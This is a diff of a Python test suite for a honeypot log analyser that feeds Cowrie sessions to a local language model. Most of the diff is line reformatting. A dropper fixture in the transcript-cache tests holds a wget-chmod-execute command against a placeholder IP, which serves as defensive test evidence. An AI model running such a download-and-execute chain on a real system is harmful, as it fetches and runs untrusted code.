@@ -217,7 +217,9 @@ class SessionAccumulatorTests(unittest.TestCase):
 
     def test_captured_close_is_distinct_from_idle_finalization(self):
         accumulator = worker.SessionAccumulator("session-fixture")
-        self.assertEqual(accumulator.document()["terminal_observation"], worker.TERMINAL_OBSERVATION_OPEN)
+        self.assertEqual(
+            accumulator.document()["terminal_observation"], worker.TERMINAL_OBSERVATION_OPEN
+        )
         close = self.event(event_id="cowrie.session.closed")
         close["_id"] = "close"
         accumulator.add_event(close, 12000)
@@ -280,7 +282,9 @@ class SessionAccumulatorTests(unittest.TestCase):
             self.assertEqual(llm_worker.collect_session_events(), 0)
         body = fake_es.search.call_args.kwargs["body"]
         filters = body["query"]["bool"]["filter"]
-        self.assertIn({"terms": {"honeypot.eventid": list(worker.COWRIE_SESSION_EVENT_IDS)}}, filters)
+        self.assertIn(
+            {"terms": {"honeypot.eventid": list(worker.COWRIE_SESSION_EVENT_IDS)}}, filters
+        )
         self.assertFalse(any("event.sensor" in str(item) for item in filters))
         self.assertEqual(body["sort"], [{"@timestamp": {"order": "asc"}}])
 
@@ -306,7 +310,11 @@ class SessionAccumulatorTests(unittest.TestCase):
         llm_worker = worker.LLMWorker(config(), es=fake_es)
         with (
             patch.object(llm_worker, "load_checkpoint", return_value="2026-08-01T00:00:00Z"),
-            patch.object(llm_worker, "load_accumulator", return_value=worker.SessionAccumulator("scanner-only-fixture")),
+            patch.object(
+                llm_worker,
+                "load_accumulator",
+                return_value=worker.SessionAccumulator("scanner-only-fixture"),
+            ),
             patch.object(llm_worker, "save_checkpoint") as save_checkpoint,
         ):
             self.assertEqual(llm_worker.collect_session_events(), 1)
@@ -373,7 +381,10 @@ class OfflineEngagementAggregateTests(unittest.TestCase):
         )
         self.assertEqual(non_benign["covered_session_count"], 1)
         self.assertEqual(non_benign[worker.ENGAGEMENT_CAPTURED_CLOSE_RATE_KEY]["rate"], 1.0)
-        self.assertEqual(non_benign["labeled_benign_baseline"]["status"], worker.ENGAGEMENT_INSUFFICIENT_LABELED_DATA)
+        self.assertEqual(
+            non_benign["labeled_benign_baseline"]["status"],
+            worker.ENGAGEMENT_INSUFFICIENT_LABELED_DATA,
+        )
 
         reports = []
         for session_id, terminal_observation, capture_coverage in (
@@ -469,7 +480,9 @@ class OfflineEngagementAggregateTests(unittest.TestCase):
         self.assertEqual(report["terminal_observation_ambiguity"], worker.ENGAGEMENT_AMBIGUITY)
 
     def test_committed_corpus_is_offline_and_has_no_eligible_rate(self):
-        report = worker.aggregate_labeled_engagement(worker.read_jsonl(worker.DEFAULT_ENGAGEMENT_CORPUS))
+        report = worker.aggregate_labeled_engagement(
+            worker.read_jsonl(worker.DEFAULT_ENGAGEMENT_CORPUS)
+        )
         self.assertEqual(report["corpus_event_count"], 27)
         self.assertEqual(report["corpus_cowrie_event_count"], 10)
         self.assertEqual(report["corpus_session_count"], 4)
@@ -487,7 +500,9 @@ class OfflineEngagementAggregateTests(unittest.TestCase):
         output = StringIO()
         with (
             patch.object(sys, "argv", ["worker.py", "--offline-engagement-aggregate"]),
-            patch.object(worker.Config, "from_env", side_effect=AssertionError("config must not be read")),
+            patch.object(
+                worker.Config, "from_env", side_effect=AssertionError("config must not be read")
+            ),
             redirect_stdout(output),
         ):
             self.assertEqual(worker.main(), 0)
@@ -557,7 +572,8 @@ class AnnotationSchemaGrammarBoundTests(unittest.TestCase):
         for annotation in self.ANNOTATIONS:
             for field, bound in self._string_bounds(annotation.model_json_schema()):
                 self.assertLessEqual(
-                    bound, contracts.MAX_ANNOTATION_STRING,
+                    bound,
+                    contracts.MAX_ANNOTATION_STRING,
                     f"{annotation.__name__} {field} declares maxLength={bound}; Ollama's "
                     f"grammar compiler rejects the whole schema above "
                     f"{contracts.MAX_ANNOTATION_STRING} (#1748)",
@@ -664,8 +680,12 @@ class CycleStageIsolationTests(unittest.TestCase):
     def _es_api_error(status: int, error_type: str = "cluster_block_exception"):
         from elastic_transport import ApiResponseMeta, HttpHeaders
 
-        meta = ApiResponseMeta(status=status, http_version="1.1", headers=HttpHeaders({}), duration=0.0, node=None)
-        return worker.ApiError(f"{status} from Elasticsearch", meta, {"error": {"type": error_type}})
+        meta = ApiResponseMeta(
+            status=status, http_version="1.1", headers=HttpHeaders({}), duration=0.0, node=None
+        )
+        return worker.ApiError(
+            f"{status} from Elasticsearch", meta, {"error": {"type": error_type}}
+        )
 
     def test_a_429_from_elasticsearch_is_deferred_not_a_stage_failure(self):
         # #2917: a flood-stage-watermark 429 means the worker did its job and
@@ -674,14 +694,18 @@ class CycleStageIsolationTests(unittest.TestCase):
         w = self._worker()
         w.analyze_daily_report = lambda: (_ for _ in ()).throw(self._es_api_error(429))
         result = w.run_once()
-        self.assertNotIn("stage_errors", result, "a sink-unavailable failure must not flip ok=False")
+        self.assertNotIn(
+            "stage_errors", result, "a sink-unavailable failure must not flip ok=False"
+        )
         self.assertEqual(result["sink_errors"], {"daily_report": "ApiError"})
         self.assertEqual(result["reports"], 0)
 
     def test_a_503_from_elasticsearch_is_also_deferred(self):
         w = self._worker()
         w.analyze_daily_report = lambda: 1
-        w.analyze_ready_sessions = lambda: (_ for _ in ()).throw(self._es_api_error(503, "unavailable_shards_exception"))
+        w.analyze_ready_sessions = lambda: (_ for _ in ()).throw(
+            self._es_api_error(503, "unavailable_shards_exception")
+        )
         result = w.run_once()
         self.assertNotIn("stage_errors", result)
         self.assertEqual(result["sink_errors"], {"sessions": "ApiError"})
@@ -691,7 +715,9 @@ class CycleStageIsolationTests(unittest.TestCase):
         # query, a missing index it should have created) and must still count.
         w = self._worker()
         w.analyze_daily_report = lambda: 1
-        w.analyze_payloads = lambda: (_ for _ in ()).throw(self._es_api_error(400, "parsing_exception"))
+        w.analyze_payloads = lambda: (_ for _ in ()).throw(
+            self._es_api_error(400, "parsing_exception")
+        )
         result = w.run_once()
         self.assertEqual(result["stage_errors"], {"payloads": "ApiError"})
         self.assertNotIn("sink_errors", result)
@@ -737,7 +763,9 @@ class HealthcheckSinkErrorTests(unittest.TestCase):
         self.assertEqual(document["sink_errors"], {"daily_report": "ApiError"})
         self.assertNotIn("stage_errors", document)
         self.assertLessEqual(
-            (dt.now(UTC) - dt.fromisoformat(document["updated_at"].replace("Z", "+00:00"))).total_seconds(),
+            (
+                dt.now(UTC) - dt.fromisoformat(document["updated_at"].replace("Z", "+00:00"))
+            ).total_seconds(),
             60,
             "the status document must be fresh, or this test would pass for the wrong reason",
         )
@@ -774,8 +802,9 @@ class ElasticsearchPreflightTests(unittest.TestCase):
         # The module's own Config helper, not a second Config.from_env()
         # convention: env parsing is EndpointAndGateTests' subject, and what
         # es_preflight actually reads is dry_run and es_host.
-        return config(enabled=True, dry_run=False, allow_captured_data=True,
-                      session_enabled=True, **changes)
+        return config(
+            enabled=True, dry_run=False, allow_captured_data=True, session_enabled=True, **changes
+        )
 
     def _client(self, ping):
         client = MagicMock()
@@ -882,7 +911,9 @@ class StartupPreflightIntegrationTests(unittest.TestCase):
         ):
             patcher.start()
             self.addCleanup(patcher.stop)
-        self.cfg = config(enabled=True, dry_run=False, allow_captured_data=True, session_enabled=True)
+        self.cfg = config(
+            enabled=True, dry_run=False, allow_captured_data=True, session_enabled=True
+        )
 
     def _run_main(self, ping):
         client = MagicMock()
@@ -890,10 +921,12 @@ class StartupPreflightIntegrationTests(unittest.TestCase):
         instance = MagicMock()
         instance.run_once.return_value = {"mode": "captured-data", "sessions": 0}
         err = StringIO()
-        with patch.object(worker.Config, "from_env", return_value=self.cfg), \
-                patch("worker.Elasticsearch", return_value=client), \
-                patch.object(worker, "LLMWorker", return_value=instance), \
-                redirect_stderr(err):
+        with (
+            patch.object(worker.Config, "from_env", return_value=self.cfg),
+            patch("worker.Elasticsearch", return_value=client),
+            patch.object(worker, "LLMWorker", return_value=instance),
+            redirect_stderr(err),
+        ):
             code = worker.main()
         return code, instance, err.getvalue()
 
@@ -937,8 +970,7 @@ class StartupPreflightIntegrationTests(unittest.TestCase):
         # signature of a bare #66 base-compose bring-up, so it has to be named
         # as such immediately rather than waiting on es_preflight's live ping
         # to time out against a route that was never wired.
-        with patch.dict(os.environ, {"ES_HOST": ""}), \
-                patch.object(worker, "es_preflight") as probe:
+        with patch.dict(os.environ, {"ES_HOST": ""}), patch.object(worker, "es_preflight") as probe:
             code, instance, err = self._run_main(ping=True)
         self.assertEqual(code, 1)
         probe.assert_not_called()
@@ -1071,7 +1103,9 @@ class GPUQueueVendoringTests(unittest.TestCase):
 class OllamaContractTests(unittest.TestCase):
     def test_default_model_matches_approved_session_slot(self):
         manifest = json.loads(
-            (Path(__file__).resolve().parents[2] / "analysis/ghidra/models/approved-models.json").read_text()
+            (
+                Path(__file__).resolve().parents[2] / "analysis/ghidra/models/approved-models.json"
+            ).read_text()
         )
         with patch.dict(os.environ, {}, clear=True):
             parsed = worker.Config.from_env()
@@ -1082,9 +1116,7 @@ class OllamaContractTests(unittest.TestCase):
         fake_response.is_redirect = False
         fake_response.is_permanent_redirect = False
         fake_response.raise_for_status.return_value = None
-        fake_response.json.return_value = {
-            "models": [{"name": "qwen3.5:4b", "digest": "b" * 64}]
-        }
+        fake_response.json.return_value = {"models": [{"name": "qwen3.5:4b", "digest": "b" * 64}]}
         fake_session = MagicMock()
         fake_session.get.return_value = fake_response
         with patch.object(worker.requests, "Session", return_value=fake_session):
@@ -1121,7 +1153,9 @@ class OllamaContractTests(unittest.TestCase):
             annotation, telemetry = client.analyze("fixture prompt", SessionAnalysis)
         request = fake_session.post.call_args.kwargs
         manifest = json.loads(
-            (Path(__file__).resolve().parents[2] / "analysis/ghidra/models/approved-models.json").read_text()
+            (
+                Path(__file__).resolve().parents[2] / "analysis/ghidra/models/approved-models.json"
+            ).read_text()
         )
         approved = manifest["slots"]["sessions"]["runtime_request"]
         # The benchmark's qualification request is deliberately larger than
@@ -1230,11 +1264,14 @@ class OllamaContractTests(unittest.TestCase):
         fake_es = MagicMock()
         llm_worker = worker.LLMWorker(config(embedding_enabled=True), es=fake_es, model=fake_client)
         accumulator = worker.SessionAccumulator(
-            session_id="sess-1", source_index="honeypot-v2-cowrie",
+            session_id="sess-1",
+            source_index="honeypot-v2-cowrie",
         )
         accumulator.commands = ["whoami"]
         accumulator.command_count = 1
-        with patch.object(worker.LLMWorker, "ready_sessions", return_value=[("state-1", accumulator)]):
+        with patch.object(
+            worker.LLMWorker, "ready_sessions", return_value=[("state-1", accumulator)]
+        ):
             completed = llm_worker.analyze_ready_sessions()
         self.assertEqual(completed, 1)
         indexed = fake_es.index.call_args_list[0].kwargs["document"]
@@ -1258,13 +1295,18 @@ class OllamaContractTests(unittest.TestCase):
         fake_es = MagicMock()
         llm_worker = worker.LLMWorker(config(embedding_enabled=True), es=fake_es, model=fake_client)
         accumulator = worker.SessionAccumulator(
-            session_id="sess-2", source_index="honeypot-v2-cowrie",
+            session_id="sess-2",
+            source_index="honeypot-v2-cowrie",
         )
         accumulator.commands = ["whoami"]
         accumulator.command_count = 1
-        with patch.object(worker.LLMWorker, "ready_sessions", return_value=[("state-2", accumulator)]):
+        with patch.object(
+            worker.LLMWorker, "ready_sessions", return_value=[("state-2", accumulator)]
+        ):
             completed = llm_worker.analyze_ready_sessions()
-        self.assertEqual(completed, 1, "an embedding failure must not fail the surrounding session analysis")
+        self.assertEqual(
+            completed, 1, "an embedding failure must not fail the surrounding session analysis"
+        )
         indexed = fake_es.index.call_args_list[0].kwargs["document"]
         self.assertNotIn("embedding", indexed)
 
@@ -1289,7 +1331,9 @@ class OllamaContractTests(unittest.TestCase):
         ]
         fake_client = MagicMock()
         fake_client.model_digest.return_value = "a" * 64
-        fake_client.analyze.side_effect = [(item, {"prompt_tokens": 100, "output_tokens": 30}) for item in responses]
+        fake_client.analyze.side_effect = [
+            (item, {"prompt_tokens": 100, "output_tokens": 30}) for item in responses
+        ]
         fake_client.wait_until_unloaded.return_value = 32000
         with patch.object(worker, "OllamaClient", return_value=fake_client):
             result = worker.run_synthetic_model_canary(config(enabled=True), idle_timeout=90)
@@ -1308,8 +1352,14 @@ class TranscriptCacheTests(unittest.TestCase):
     DROPPER = ["cd /tmp", "wget http://198.51.100.7:4444/i;chmod 777 i;./i"]
 
     def _analysis(self):
-        return SessionAnalysis(summary="A dropper downloaded and ran a payload.", intent="payload-deployment",
-                               mitre_attack=["T1105"], iocs=[], severity="high", confidence="high")
+        return SessionAnalysis(
+            summary="A dropper downloaded and ran a payload.",
+            intent="payload-deployment",
+            mitre_attack=["T1105"],
+            iocs=[],
+            severity="high",
+            confidence="high",
+        )
 
     def _run(self, es, client, commands, cfg=None):
         llm_worker = worker.LLMWorker(cfg or config(), es=es, model=client)
@@ -1323,14 +1373,21 @@ class TranscriptCacheTests(unittest.TestCase):
     def _client(self):
         client = MagicMock()
         client.model_digest.return_value = "a" * 64
-        client.analyze.return_value = (self._analysis(), {"prompt_tokens": 1000, "output_tokens": 160})
+        client.analyze.return_value = (
+            self._analysis(),
+            {"prompt_tokens": 1000, "output_tokens": 160},
+        )
         return client
 
     def test_key_ignores_whitespace_but_not_evidence(self):
-        k = lambda cmds, auth=True, prompt="session-v5", digest="a" * 64: contracts.transcript_key(cmds, auth, prompt, digest)  # noqa: E731
+        k = lambda cmds, auth=True, prompt="session-v5", digest="a" * 64: contracts.transcript_key(  # noqa: E731 - test shorthand
+            cmds, auth, prompt, digest
+        )
         base = k(["start", "wget http://198.51.100.7/i"])
         self.assertEqual(base, k(["start ", "", "wget   http://198.51.100.7/i"]))
-        self.assertNotEqual(base, k(["start", "wget http://198.51.100.8/i"]), "a different C2 is different evidence")
+        self.assertNotEqual(
+            base, k(["start", "wget http://198.51.100.8/i"]), "a different C2 is different evidence"
+        )
         self.assertNotEqual(base, k(["start", "wget http://198.51.100.7/i"], auth=False))
         self.assertNotEqual(base, k(["start", "wget http://198.51.100.7/i"], prompt="session-v6"))
         self.assertNotEqual(base, k(["start", "wget http://198.51.100.7/i"], digest="b" * 64))
@@ -1344,18 +1401,34 @@ class TranscriptCacheTests(unittest.TestCase):
         client.analyze.assert_called_once()
         self.assertFalse(doc["cache_hit"])
         self.assertEqual(doc["reused_from"], "")
-        self.assertEqual(doc["transcript_key"],
-                         contracts.transcript_key(self.DROPPER, False, worker.SESSION_PROMPT_VERSION, "a" * 64))
+        self.assertEqual(
+            doc["transcript_key"],
+            contracts.transcript_key(self.DROPPER, False, worker.SESSION_PROMPT_VERSION, "a" * 64),
+        )
         query = es.search.call_args.kwargs["query"]["bool"]["filter"]
         self.assertIn({"term": {"cache_hit": False}}, query, "only originals are reused")
 
     def test_hit_reuses_the_verdict_without_a_model_call(self):
         es = MagicMock()
-        es.search.return_value = {"hits": {"hits": [{"_source": {
-            "analysis_id": "orig-1", "@timestamp": "2026-12-01T10:00:00Z",
-            "summary": "A dropper downloaded and ran a payload.", "intent": "payload-deployment",
-            "mitre_attack": ["T1105"], "iocs": ["http://198.51.100.7:4444/i"], "severity": "high",
-            "model_severity": "high", "confidence": "high"}}]}}
+        es.search.return_value = {
+            "hits": {
+                "hits": [
+                    {
+                        "_source": {
+                            "analysis_id": "orig-1",
+                            "@timestamp": "2026-12-01T10:00:00Z",
+                            "summary": "A dropper downloaded and ran a payload.",
+                            "intent": "payload-deployment",
+                            "mitre_attack": ["T1105"],
+                            "iocs": ["http://198.51.100.7:4444/i"],
+                            "severity": "high",
+                            "model_severity": "high",
+                            "confidence": "high",
+                        }
+                    }
+                ]
+            }
+        }
         client = self._client()
         w, completed, doc = self._run(es, client, self.DROPPER)
         self.assertEqual(completed, 1)
@@ -1364,8 +1437,11 @@ class TranscriptCacheTests(unittest.TestCase):
         self.assertEqual(doc["reused_from"], "orig-1")
         self.assertEqual(doc["done_reason"], "cache")
         self.assertEqual(doc["session_id"], "sess-c", "per-session fields stay this session's")
-        self.assertEqual(doc["iocs"], contracts.extract_iocs("\n".join(self.DROPPER)),
-                         "IOCs come from this session's transcript, not the cached one")
+        self.assertEqual(
+            doc["iocs"],
+            contracts.extract_iocs("\n".join(self.DROPPER)),
+            "IOCs come from this session's transcript, not the cached one",
+        )
         self.assertEqual(w.session_cache_hits, 1)
         # second lookup of the same key in this process does not query ES again
         es.search.reset_mock()
@@ -1396,7 +1472,9 @@ class TranscriptCacheTests(unittest.TestCase):
         es = MagicMock()
         es.indices.exists.return_value = True
         worker.LLMWorker(config(), es=es, model=self._client()).ensure_indices()
-        es.indices.put_mapping.assert_called_once_with(index=worker.ANALYSIS_INDEX, properties=worker.CACHE_FIELDS)
+        es.indices.put_mapping.assert_called_once_with(
+            index=worker.ANALYSIS_INDEX, properties=worker.CACHE_FIELDS
+        )
 
 
 class PayloadSafetyTests(unittest.TestCase):
@@ -1418,7 +1496,9 @@ class PayloadSafetyTests(unittest.TestCase):
             self.assertEqual(len(found), 1)
             self.assertEqual(found[0][1], text_path.read_bytes())
             if link is not None:
-                self.assertNotEqual(found[0][0], worker.hashlib.sha256(outside.read_bytes()).hexdigest())
+                self.assertNotEqual(
+                    found[0][0], worker.hashlib.sha256(outside.read_bytes()).hexdigest()
+                )
             outside.unlink()
 
     def test_scan_candidates_never_retain_raw_bytes(self):
@@ -1505,7 +1585,9 @@ class PayloadSafetyTests(unittest.TestCase):
             self.assertEqual(len(indexed_ids), 2)
             self.assertEqual(w.analyze_payloads(), 1)
             self.assertEqual(len(indexed_ids), 3)
-            self.assertEqual(len(set(indexed_ids)), 3, "each cycle must analyze a different file, not repeat one")
+            self.assertEqual(
+                len(set(indexed_ids)), 3, "each cycle must analyze a different file, not repeat one"
+            )
             # A fourth cycle has nothing new left to analyze.
             self.assertEqual(w.analyze_payloads(), 0)
 
